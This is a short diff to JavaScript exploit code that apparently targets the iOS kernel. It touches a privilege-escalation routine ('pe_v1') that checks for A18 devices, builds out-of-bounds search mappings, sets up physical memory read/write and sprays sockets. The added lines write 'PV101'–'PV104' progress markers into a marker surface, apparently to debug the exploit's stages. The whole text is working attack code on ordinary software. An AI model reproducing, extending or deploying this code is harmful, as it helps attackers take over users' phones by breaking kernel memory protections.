@@ -1082,6 +1082,7 @@
   let kernel_slide = 0n;
   let is_a18_devices = false;
   function pe_v1() {
+    uwrite64(_marker_surface + 0x3F08n, 0x5056313031000000n); // "PV101\0\0\0"
     let n_of_total_search_mapping_pages = 0x1000n * 0x10n;
     if (is_a18_devices) {
       n_of_total_search_mapping_pages = 0x10n * 0x10n;
@@ -1094,7 +1095,9 @@
     let n_of_search_mappings = total_search_mapping_size / search_mapping_size;
     let read_buffer = calloc(1n, oob_size);
     let write_buffer = calloc(1n, oob_size);
+    uwrite64(_marker_surface + 0x3F08n, 0x5056313032000000n); // "PV102\0\0\0"
     initialize_physical_read_write(n_of_oob_pages * PAGE_SIZE);
+    uwrite64(_marker_surface + 0x3F08n, 0x5056313033000000n); // "PV103\0\0\0"
     let wired_mapping = new_bigint();
     let wired_mapping_size = 1024n * 1024n * 1024n * 3n;
     if (is_a18_devices) {
@@ -1122,6 +1125,7 @@
         }
         search_mappings.push(search_mapping_address);
       }
+      uwrite64(_marker_surface + 0x3F08n, 0x5056313034000000n); // "PV104\0\0\0"
       socket_ports = [];
       socket_pcb_ids = [];
       socket_ports_count = 0n;
